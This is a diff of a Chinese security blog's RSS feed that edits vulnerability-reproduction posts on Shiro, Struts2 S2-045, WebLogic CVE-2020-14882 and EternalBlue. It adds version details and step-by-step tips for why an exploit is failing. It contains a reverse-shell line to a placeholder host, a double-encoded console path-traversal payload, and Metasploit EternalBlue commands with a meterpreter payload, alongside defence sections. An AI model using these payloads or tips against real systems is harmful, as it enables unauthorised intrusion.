@@ -319,7 +319,8 @@
 &lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 Shiro → ② 获取 AES 密钥 → ③ 构造 payload → ④ 加密 → ⑤ 发送 Cookie → ⑥ RCE&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="二漏洞信息"&gt;二、漏洞信息
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;CVE-2016-4437
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;影响：Apache Shiro 1.2.4 及之前
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;影响：Apache Shiro &amp;lt; 1.2.4（内置硬编码 AES 密钥）
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;注意：1.2.4+ 移除了默认密钥，但如果运维自定义的密钥泄露，照样能打
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;入口：rememberMe Cookie
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;类型：Java 反序列化 → JNDI → RCE&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="三利用步骤"&gt;三、利用步骤
@@ -332,10 +333,18 @@
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;7&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# → 设置到 rememberMe Cookie&lt;/span&gt;
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;8&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# → 访问目标&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="四防御加固"&gt;四、防御加固
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到 Shiro 1.2.5+
+&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到 1.2.4+ 并确认没有沿用默认密钥
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;更换 AES 密钥（不要使用默认）
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;禁用反序列化
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;WAF 拦截超长 rememberMe Cookie&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;h2 id="打不通按这个顺序查"&gt;打不通，按这个顺序查
+&lt;/h2&gt;&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;&lt;code&gt;rememberMe&lt;/code&gt; 没生效&lt;/strong&gt;：登录时不勾&amp;quot;记住我&amp;quot;，服务端不会返回这个 Cookie，也就没有入口。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;密钥不是默认的&lt;/strong&gt;：先用密钥爆破工具（shiro_attack 这类）跑一遍，爆破失败就别硬造 payload。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Cookie 被截断&lt;/strong&gt;：WAF 常按长度或特征拦 &lt;code&gt;rememberMe&lt;/code&gt;，删掉多余字节、分段发送都不行的话，说明这条链路被堵。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;gadget 不可用&lt;/strong&gt;：目标 classpath 里没有 CommonsCollections，换别的链试，不是 payload 写错。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;JDK 版本限制&lt;/strong&gt;：高版本 JDK 对 JNDI 远程类加载有限制，走到这一步要换本地 gadget。&lt;/li&gt;
+&lt;/ol&gt;
 &lt;h2 id="五小结"&gt;五、小结
 &lt;/h2&gt;&lt;p&gt;Shiro rememberMe 是 Java 反序列化最经典的 RCE 漏洞。&lt;strong&gt;更换默认密钥 + 升级版本&lt;/strong&gt;是核心防御。&lt;/p&gt;</description></item><item><title>SQL注入原理与防御</title><link>https://www.souljian.cn/p/751088190/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088190/</guid><description>&lt;h2 id="一sql-注入攻击链"&gt;一、SQL 注入攻击链
 &lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/sql-injection-chain.svg" alt="SQL 注入攻击链" /&gt;
@@ -415,7 +424,8 @@
 &lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 Struts2 → ② 确认版本 → ③ Content-Type → ④ OGNL 执行 → ⑤ 反弹 Shell&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="二漏洞信息"&gt;二、漏洞信息
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;CVE-2017-5638
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;影响：Struts 2.3.x / 2.5.0~2.5.10
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;影响：Struts 2.3.5 ~ 2.3.31、2.5 ~ 2.5.10
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;修复：2.3.32、2.5.10.1（更高版本同样安全）
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;入口：Content-Type header
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;类型：OGNL 表达式注入&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="三利用步骤"&gt;三、利用步骤
@@ -423,9 +433,17 @@
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;→ 触发 OGNL 表达式执行
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;→ 反弹 Shell：bash -i &amp;gt;&amp;amp; /dev/tcp/xxx/4444&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="四防御加固"&gt;四、防御加固
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到 Struts 2.5.11+ 或 2.3.32+
+&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到 2.5.10.1+ 或 2.3.32+
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;WAF 拦截 Content-Type 异常值
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;网络隔离：不暴露公网&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;h2 id="打不通按这个顺序查"&gt;打不通，按这个顺序查
+&lt;/h2&gt;&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;版本不在射程&lt;/strong&gt;：2.3.5 之前和 2.5.10.1 之后都打不了，先确认版本再谈 payload。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Content-Type 被 WAF 拦&lt;/strong&gt;：S2-045 的 payload 全在那一个头里，WAF 第一件事就是查它。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;OGNL 被限制&lt;/strong&gt;：Struts 2.5.10.1 之后沙箱化，老 payload 直接失效。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;字符被二次解码&lt;/strong&gt;：&lt;code&gt;%{...}&lt;/code&gt; 里带特殊符号时注意编码层数，多数失败卡在这里。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;回显问题&lt;/strong&gt;：S2-045 本身不回显，验证要用带外请求先证明执行成功。&lt;/li&gt;
+&lt;/ol&gt;
 &lt;h2 id="五小结"&gt;五、小结
 &lt;/h2&gt;&lt;p&gt;S2-045 是 Struts2 最经典的远程代码执行漏洞之一。防御核心是&lt;strong&gt;升级框架版本 + WAF 防护&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>ThinkPHP5x-RCE漏洞复现</title><link>https://www.souljian.cn/p/751088179/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088179/</guid><description>&lt;h2 id="一thinkphp-rce-利用链"&gt;一、ThinkPHP RCE 利用链
 &lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/thinkphp-rce-chain.svg" alt="ThinkPHP RCE 利用链" /&gt;
@@ -451,17 +469,27 @@
 &lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 → ② 确认版本 → ③ 开启 T3 → ④ 构造 payload → ⑤ 发送 EXP → ⑥ Shell&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="二漏洞信息"&gt;二、漏洞信息
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;CVE-2020-14882
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;影响：WebLogic 10.3.6 / 12.1.3 / 12.2.1
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;模块：WLS-WSAT（无需登录）
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;入口：/wls-wsat/CoordinatorPortType&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;影响：WebLogic 10.3.6.0、12.1.3.0、12.2.1.3、12.2.1.4（未打 2020 年 10 月 CPU）
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;入口：/console 未授权访问，路径穿越后可进入管理台
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;配套：常与 CVE-2020-14883 组合，从控制台执行命令
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;易混：/wls-wsat/CoordinatorPortType 是 CVE-2017-10271，不是这一个&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="三利用步骤"&gt;三、利用步骤
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;确认版本 → 构造 JNDI 反序列化 payload
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;→ 发送至 /wls-wsat/CoordinatorPortType
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;→ 反弹 Shell&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;确认版本 → 访问带编码的 /console 路径，看是否跳过登录
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;→ 进入控制台后，用 CVE-2020-14883 的 handle 字段执行命令
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;→ 常见路径穿越写法：/console/css/%252e%252e%252fconsole.portal
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;→ 注意：直连返回 302 跳登录不代表没洞，要按编码后的路径再试&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="四防御加固"&gt;四、防御加固
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到 WebLogic 12.2.1.4+
+&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到 2020 年 10 月 CPU 及之后的版本（12.2.1.4 需打该补丁）
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;关闭 T3 协议
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;WAF 拦截 /wls-wsat/ 路径&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;h2 id="打不通按这个顺序查"&gt;打不通，按这个顺序查
+&lt;/h2&gt;&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;路径编码不对&lt;/strong&gt;：&lt;code&gt;%252e&lt;/code&gt; 是双重编码，手敲容易漏一层，用脚本发。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;版本已打补丁&lt;/strong&gt;：2020 年 10 月之后的 CPU 基本都修了。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;console 被关&lt;/strong&gt;：有些环境直接禁用控制台，这条链就断了。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;看到 302 就放弃&lt;/strong&gt;：未授权访问常表现为跳登录，真正要看的是编码后路径的响应体。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;把 14882 当成 10271&lt;/strong&gt;：一个打 console，一个打 wls-wsat，payload 完全不通用。&lt;/li&gt;
+&lt;/ol&gt;
 &lt;h2 id="五小结"&gt;五、小结
 &lt;/h2&gt;&lt;p&gt;CVE-2020-14882 是 WebLogic 最危险的漏洞之一（无需登录即可 RCE）。防御核心是&lt;strong&gt;升级补丁 + 关闭 T3&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>XSS原理与防御</title><link>https://www.souljian.cn/p/751088173/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088173/</guid><description>&lt;h2 id="一xss-攻击链"&gt;一、XSS 攻击链
 &lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/xss-attack-flow.svg" alt="XSS 攻击流程" /&gt;
@@ -820,16 +848,27 @@
 &lt;h2 id="四小结"&gt;四、小结
 &lt;/h2&gt;&lt;p&gt;业务逻辑漏洞&lt;strong&gt;无法用 WAF 完全防护&lt;/strong&gt;，必须在&lt;strong&gt;业务代码层面&lt;/strong&gt;实现权限校验和参数验证。&lt;/p&gt;</description></item><item><title>永恒之蓝漏洞复现</title><link>https://www.souljian.cn/p/751088164/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088164/</guid><description>&lt;h2 id="一永恒之蓝攻击链"&gt;一、永恒之蓝攻击链
 &lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/eternalblue-attack-chain.svg" alt="永恒之蓝攻击链" /&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 扫描 SMB 端口 → ② 发送恶意 SMB 包 → ③ 内存破坏 → ④ 执行 Shellcode → ⑤ 横向传播&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="二利用步骤"&gt;二、利用步骤
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;1&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# nmap 扫描&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;2&lt;/span&gt;&lt;span class="cl"&gt;nmap -p445 --script&lt;span class="o"&gt;=&lt;/span&gt;smb-vuln-ms17-010 target
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;3&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;4&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# metasploit 利用&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;5&lt;/span&gt;&lt;span class="cl"&gt;use exploit/windows/smb/ms17_010_eternalblue
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;6&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;set&lt;/span&gt; RHOSTS target
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;7&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;set&lt;/span&gt; PAYLOAD windows/x64/meterpreter/reverse_tcp
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;8&lt;/span&gt;&lt;span class="cl"&gt;exploit&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 1&lt;/span&gt;&lt;span class="cl"&gt;① 扫描 SMB 端口 → ② 发送恶意 SMB 包 → ③ 内存破坏 → ④ 执行 Shellcode → ⑤ 横向传播
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 2&lt;/span&gt;&lt;span class="cl"&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 3&lt;/span&gt;&lt;span class="cl"&gt;## 影响面与前提
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 4&lt;/span&gt;&lt;span class="cl"&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 5&lt;/span&gt;&lt;span class="cl"&gt;```text
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 6&lt;/span&gt;&lt;span class="cl"&gt;漏洞编号：MS17-010
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 7&lt;/span&gt;&lt;span class="cl"&gt;影响系统：Windows Vista / 7 / 8.1 / 10（1607 之前）
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 8&lt;/span&gt;&lt;span class="cl"&gt; Server 2008 / 2008 R2 / 2012 / 2012 R2 / 2016
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 9&lt;/span&gt;&lt;span class="cl"&gt;前提条件：445 端口可达 + SMBv1 启用 + 未打 MS17-010
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;10&lt;/span&gt;&lt;span class="cl"&gt;补丁：MS17-010（KB4013389 等）&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 1&lt;/span&gt;&lt;span class="cl"&gt;## 二、利用步骤
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 2&lt;/span&gt;&lt;span class="cl"&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 3&lt;/span&gt;&lt;span class="cl"&gt;```bash
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 4&lt;/span&gt;&lt;span class="cl"&gt;# nmap 扫描
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 5&lt;/span&gt;&lt;span class="cl"&gt;nmap -p445 --script=smb-vuln-ms17-010 target
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 6&lt;/span&gt;&lt;span class="cl"&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 7&lt;/span&gt;&lt;span class="cl"&gt;# metasploit 利用
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 8&lt;/span&gt;&lt;span class="cl"&gt;use exploit/windows/smb/ms17_010_eternalblue
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 9&lt;/span&gt;&lt;span class="cl"&gt;set RHOSTS target
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;10&lt;/span&gt;&lt;span class="cl"&gt;set PAYLOAD windows/x64/meterpreter/reverse_tcp
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;11&lt;/span&gt;&lt;span class="cl"&gt;exploit&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="三传播机制"&gt;三、传播机制
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;WannaCry 勒索病毒利用永恒之蓝传播
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;自动扫描内网 SMB 端口 → 自动利用 → 自动加密文件 → 索要比特币&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
@@ -837,6 +876,14 @@
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;关闭 SMBv1 · 打 MS17-010 补丁
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;防火墙关闭 445 端口
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;监控异常 SMB 连接&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;h2 id="打不通按这个顺序查"&gt;打不通，按这个顺序查
+&lt;/h2&gt;&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;445 不通&lt;/strong&gt;：先 &lt;code&gt;nc -zv target 445&lt;/code&gt;，很多环境只对内网开放。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;已打补丁&lt;/strong&gt;：用 &lt;code&gt;nmap --script smb-vuln-ms17-010&lt;/code&gt; 确认，返回 NOT VULNERABLE 就别再试。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;SMBv1 已关&lt;/strong&gt;：这个漏洞依赖 SMBv1，关掉之后利用链根本走不到。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;架构不匹配&lt;/strong&gt;：x64 目标和 x86 payload 混用会直接崩，Meterpreter 起不来。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;利用本身有崩溃风险&lt;/strong&gt;：蓝屏、重启都发生过。只对授权目标做，动手前确认有快照或回滚方案。&lt;/li&gt;
+&lt;/ol&gt;
 &lt;h2 id="五小结"&gt;五、小结
 &lt;/h2&gt;&lt;p&gt;永恒之蓝是 SMBv1 的远程代码执行漏洞，可导致整个内网沦陷。防御核心是&lt;strong&gt;关闭 SMBv1 + 打补丁&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>用友NC反序列化与接口RCE利用</title><link>https://www.souljian.cn/p/751088181/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088181/</guid><description>&lt;h2 id="一用友-nc-rce-利用链"&gt;一、用友 NC RCE 利用链
 &lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/yongyou-nc-rce.svg" alt="用友 NC RCE 利用链" /&gt;
